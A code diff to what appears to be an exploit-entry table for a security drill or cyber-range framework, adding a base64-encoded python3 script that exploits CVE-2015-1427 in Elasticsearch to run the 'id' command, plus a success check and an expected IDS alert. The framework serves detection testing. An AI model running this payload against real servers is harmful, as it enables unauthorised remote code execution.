@@ -237,8 +237,11 @@ CSLE_EXPLOIT_ENTRIES = {
         'description': 'CVE-2015-1427 靶标（target-csle-es1427, 9200, ES 1.4.2 + openjdk8）',
         'exploit_id': 'csle-es1427',
         'cve': ['CVE-2015-1427'],
-        'command_template': 'POST http://{target_ip}:9200/_search body: {"script_fields":{"exp":{"script":"java.lang.Math.class.forName(\\"java.lang.Runtime\\").getRuntime().exec(\\"id\\").getText()"}}}',
-        'success_criteria': '响应 fields.exp.value 回显 uid=0(java)——Groovy 沙箱绕过 RCE（需有样例文档, 由 startup 写入 blog/user 索引）',
+        # base64 包裹 python3 投递脚本（引号免疫, __TIP__ 解码后按 target_ip 替换）——与 sqli/haraka 先例同款。
+        # 旧模板是描述性伪命令（POST ... body: 引号嵌套会被 shell 吃掉, 实际不可执行），2026-12-09 补齐。
+        'command_template': 'echo IiIiQ1ZFLTIwMTUtMTQyNyBFbGFzdGljc2VhcmNoIEdyb292eSDmspnnrrHpgIPpgLjliKnnlKjvvIjku4XmjojmnYPmvJTnu4Pnjq/looPvvInjgIIKUE9TVCAvX3NlYXJjaCDluKYgc2NyaXB0X2ZpZWxkcyBHcm9vdnk6IFJ1bnRpbWUuZXhlYygiaWQiKS5nZXRUZXh0KCkKRVMgMS40LjIg5ZON5bqUIGZpZWxkcy5leHAudmFsdWVbMF0g5Zue5pi+IHVpZD3vvIhqYXZhIOeUqOaIt++8ieKAlOKAlOmcgCBzdGFydHVwIOW3suWGmeWFpeagt+S+i+aWh+aho+OAgiIiIgppbXBvcnQganNvbgppbXBvcnQgdXJsbGliLnJlcXVlc3QKClRJUCA9ICdfX1RJUF9fJwpHUk9PVlkgPSAnamF2YS5sYW5nLk1hdGguY2xhc3MuZm9yTmFtZSgiamF2YS5sYW5nLlJ1bnRpbWUiKS5nZXRSdW50aW1lKCkuZXhlYygiaWQiKS5nZXRUZXh0KCknCmJvZHkgPSB7J3NjcmlwdF9maWVsZHMnOiB7J2V4cCc6IHsnc2NyaXB0JzogR1JPT1ZZfX19CnJlcSA9IHVybGxpYi5yZXF1ZXN0LlJlcXVlc3QoCiAgICAnaHR0cDovLyVzOjkyMDAvX3NlYXJjaCcgJSBUSVAsCiAgICBkYXRhPWpzb24uZHVtcHMoYm9keSkuZW5jb2RlKCksCiAgICBoZWFkZXJzPXsnQ29udGVudC1UeXBlJzogJ2FwcGxpY2F0aW9uL2pzb24nfSwKKQpyZXNwID0ganNvbi5sb2FkKHVybGxpYi5yZXF1ZXN0LnVybG9wZW4ocmVxLCB0aW1lb3V0PTEyKSkKaGl0cyA9IHJlc3AuZ2V0KCdoaXRzJywge30pLmdldCgnaGl0cycsIFtdKQppZiBoaXRzOgogICAgcHJpbnQoaGl0c1swXS5nZXQoJ2ZpZWxkcycsIHt9KS5nZXQoJ2V4cCcsIFsnJ10pWzBdKQplbHNlOgogICAgcHJpbnQoJ1shXSBubyBoaXRzIC0g6Z225qCH57y65qC35L6L5paH5qGjKOajgOafpSBzdGFydHVwIOeahCBibG9nL3VzZXIg57Si5byV5YaZ5YWlKScpCg== | base64 -d | sed "s/__TIP__/{target_ip}/g" | python3 -',
+        'success_judge': 'uid=',
+        'success_criteria': '响应 fields.exp.value 回显 uid=(java 用户)——Groovy 沙箱绕过 RCE（需有样例文档, 由 startup 写入 blog/user 索引；success_judge=uid=, 旧版缺判据时 judge 空恒真假阳性）',
         'expected_alerts': ['DRILL 1:1000104（_search script_fields getRuntime 特征, 9200）'],
         'simulation_steps': '1',
     },
